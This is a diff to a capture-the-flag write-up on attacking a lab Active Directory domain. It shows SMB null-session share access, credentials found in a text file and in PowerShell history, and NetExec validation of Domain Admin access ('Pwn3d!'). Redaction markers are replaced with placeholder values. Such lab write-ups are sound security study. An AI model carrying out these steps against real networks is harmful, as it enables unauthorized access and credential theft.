@@ -91,7 +91,13 @@ Listing the SMB shares revealed a non-default share named `notes`.
 
 ```text
 smb: \> dir
+  .                                   D        0  Sat Sep 19 10:22:44 2026
+  ..                                DHS        0  Sat Jan 17 11:38:33 2026
   notes.txt                           A      129  Sat Jan 17 11:38:47 2026
+
+                7731967 blocks of size 4096. 1556428 blocks available
+smb: \> get notes.txt
+getting file \notes.txt of size 129 as notes.txt (0.1 KiloBytes/sec) (average 0.1 KiloBytes/sec)
 ```
 
 I accessed the `notes` share via `smbclient` using a null session and downloaded a text file found inside.
@@ -99,7 +105,11 @@ I accessed the `notes` share via `smbclient` using a null session and downloaded
 ```text
 ┌──(darkman㉿Man)-[~/CTF/Rooms/MaritiniAD]
 └─$ cat notes.txt
-[Cleartext credentials redacted]
+- Order more gin for lakeside
+- Look for an engagement ring
+- Check that notes works from Linux Mint
+
+[account]:PASSWORD
 ```
 
 The text file contained cleartext credentials. I confirmed that the account had SMB access.
@@ -130,7 +140,7 @@ After gaining interactive access as `athena.t0`, I searched the system for local
 **PowerShell history · redacted excerpt**
 
 ```text
-[Administrator account command redacted] "[password redacted]"
+[Administrator account command redacted] "PASSWORD"
 New-NetFirewallRule -DisplayName "Allow WinRM Global" [remaining arguments redacted]
 ```
 
@@ -144,7 +154,7 @@ I verified the Domain Admin credentials via NetExec.
 ┌──(darkman㉿Man)-[~/CTF/Rooms/MaritiniAD]
 └─$ [credential validation command redacted]
 SMB    10.0.31.33    445    DC01    [*] Windows 11 / Server 2025 Build 26100 x64
-SMB    10.0.31.33    445    DC01    [+] [credentials redacted] (Pwn3d!)
+SMB    10.0.31.33    445    DC01    [+] [account]:PASSWORD (Pwn3d!)
 ```
 
 The positive result on `DC01` confirmed that the credentials still worked and that the account had administrative access on the domain controller.
